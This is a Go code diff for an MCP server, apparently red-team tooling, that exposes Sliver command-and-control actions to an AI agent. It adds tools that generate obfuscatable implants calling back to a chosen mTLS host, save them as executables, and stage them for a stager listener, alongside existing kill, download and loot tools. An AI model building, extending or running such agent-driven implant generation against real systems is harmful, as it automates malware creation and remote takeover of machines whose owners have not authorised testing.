@@ -140,7 +140,10 @@ func dialSliver() (rpcpb.SliverRPCClient, *grpc.ClientConn, error) {
 	}
 	conn, err := grpc.NewClient(fmt.Sprintf("%s:%d", cfg.LHost, cfg.LPort),
 		grpc.WithTransportCredentials(credentials.NewTLS(tlsCfg)),
-		grpc.WithPerRPCCredentials(sliverTokenAuth{token: cfg.Token}))
+		grpc.WithPerRPCCredentials(sliverTokenAuth{token: cfg.Token}),
+		// Implant binaries and file transfers are far larger than gRPC's 4 MB
+		// default; Sliver's own client raises these limits too.
+		grpc.WithDefaultCallOptions(grpc.MaxCallRecvMsgSize(512<<20), grpc.MaxCallSendMsgSize(512<<20)))
 	if err != nil {
 		return nil, nil, err
 	}
@@ -153,7 +156,7 @@ func (s *Server) sliverTool(name, desc string, schema map[string]any, run func(c
 	return mcpserver.Tool{
 		Name: name, Description: desc, InputSchema: schema,
 		Call: func(ctx context.Context, args json.RawMessage) (string, bool, error) {
-			ctx, cancel := context.WithTimeout(ctx, 2*time.Minute)
+			ctx, cancel := context.WithTimeout(ctx, 9*time.Minute)
 			defer cancel()
 			rpc, conn, err := dialSliver()
 			if err != nil {
@@ -188,6 +191,8 @@ func (s *Server) mcpStructuredC2Tools() []mcpserver.Tool {
 		s.sliverDownloadTool(),
 		s.sliverKillTool(),
 		s.sliverLootTool(),
+		s.sliverGenerateTool(),
+		s.sliverStageTool(),
 	}
 	return tools
 }
@@ -521,6 +526,124 @@ func (s *Server) sliverKillTool() mcpserver.Tool {
 				return nil, err
 			}
 			return map[string]any{"killed": a.SessionID}, nil
+		})
+}
+
+// sliverGenerateTool builds an implant through the Generate RPC. The binary is
+// always written to disk (a 15 MB payload must never enter the model context)
+// and only its metadata is returned.
+func (s *Server) sliverGenerateTool() mcpserver.Tool {
+	return s.sliverTool("c2_sliver_generate",
+		"Generate a Sliver implant for an mTLS listener. The binary is saved to save_path (or a temp path) and only its metadata is returned.",
+		map[string]any{
+			"type": "object",
+			"properties": map[string]any{
+				"mtls_lhost": map[string]any{"type": "string", "description": "mTLS listener host the implant calls back to."},
+				"mtls_lport": map[string]any{"type": "integer", "description": "mTLS listener port."},
+				"os":         map[string]any{"type": "string", "description": "Target OS (default linux)."},
+				"arch":       map[string]any{"type": "string", "description": "Target arch (default amd64)."},
+				"name":       map[string]any{"type": "string", "description": "Implant name (optional)."},
+				"beacon":     map[string]any{"type": "boolean", "description": "Build a beacon instead of a session implant."},
+				"interval":   map[string]any{"type": "integer", "description": "Beacon interval seconds (default 60)."},
+				"jitter":     map[string]any{"type": "integer", "description": "Beacon jitter seconds (default 30)."},
+				"obfuscate":  map[string]any{"type": "boolean", "description": "Symbol obfuscation (slower build)."},
+				"save_path":  map[string]any{"type": "string", "description": "Where to write the binary."},
+			},
+			"required": []any{"mtls_lhost", "mtls_lport"},
+		},
+		func(ctx context.Context, rpc rpcpb.SliverRPCClient, raw json.RawMessage) (any, error) {
+			var a struct {
+				MTLSHost  string `json:"mtls_lhost"`
+				MTLSPort  int    `json:"mtls_lport"`
+				OS        string `json:"os"`
+				Arch      string `json:"arch"`
+				Name      string `json:"name"`
+				Beacon    bool   `json:"beacon"`
+				Interval  int64  `json:"interval"`
+				Jitter    int64  `json:"jitter"`
+				Obfuscate bool   `json:"obfuscate"`
+				SavePath  string `json:"save_path"`
+			}
+			if err := json.Unmarshal(raw, &a); err != nil {
+				return nil, err
+			}
+			if a.MTLSHost == "" || a.MTLSPort <= 0 || a.MTLSPort > 65535 {
+				return nil, errors.New("mtls_lhost and a valid mtls_lport are required")
+			}
+			if a.OS == "" {
+				a.OS = "linux"
+			}
+			if a.Arch == "" {
+				a.Arch = "amd64"
+			}
+			if a.Interval <= 0 {
+				a.Interval = 60
+			}
+			if a.Jitter <= 0 {
+				a.Jitter = 30
+			}
+			cfg := &clientpb.ImplantConfig{
+				GOOS:             a.OS,
+				GOARCH:           a.Arch,
+				TemplateName:     "sliver",
+				Format:           clientpb.OutputFormat_EXECUTABLE,
+				IsBeacon:         a.Beacon,
+				BeaconInterval:   a.Interval,
+				BeaconJitter:     a.Jitter,
+				ObfuscateSymbols: a.Obfuscate,
+				C2: []*clientpb.ImplantC2{
+					{URL: fmt.Sprintf("mtls://%s:%d", a.MTLSHost, a.MTLSPort)},
+				},
+				IncludeMTLS:      true,
+				HTTPC2ConfigName: "default",
+			}
+			resp, err := rpc.Generate(ctx, &clientpb.GenerateReq{Name: a.Name, Config: cfg})
+			if err != nil {
+				return nil, err
+			}
+			if resp.File == nil || len(resp.File.Data) == 0 {
+				return nil, errors.New("Sliver returned an empty implant")
+			}
+			path := strings.TrimSpace(a.SavePath)
+			if path == "" {
+				path = filepath.Join(os.TempDir(), "rtops-implant-"+resp.ImplantBuildID)
+			}
+			if err := os.WriteFile(path, resp.File.Data, 0o700); err != nil {
+				return nil, err
+			}
+			return map[string]any{
+				"implant_name": resp.ImplantName,
+				"build_id":     resp.ImplantBuildID,
+				"file_name":    resp.File.Name,
+				"size":         len(resp.File.Data),
+				"saved_to":     path,
+			}, nil
+		})
+}
+
+// sliverStageTool prepares a build for staging through a stager listener.
+func (s *Server) sliverStageTool() mcpserver.Tool {
+	return s.sliverTool("c2_sliver_stage",
+		"Stage a generated implant build (for a TCP stager listener).",
+		map[string]any{
+			"type": "object",
+			"properties": map[string]any{
+				"build_id": map[string]any{"type": "string", "description": "Implant build id from c2_sliver_generate."},
+			},
+			"required": []any{"build_id"},
+		},
+		func(ctx context.Context, rpc rpcpb.SliverRPCClient, raw json.RawMessage) (any, error) {
+			var a struct {
+				BuildID string `json:"build_id"`
+			}
+			_ = json.Unmarshal(raw, &a)
+			if a.BuildID == "" {
+				return nil, errors.New("build_id is required")
+			}
+			if _, err := rpc.StageImplantBuild(ctx, &clientpb.ImplantStageReq{Build: []string{a.BuildID}}); err != nil {
+				return nil, err
+			}
+			return map[string]any{"staged": a.BuildID}, nil
 		})
 }
 
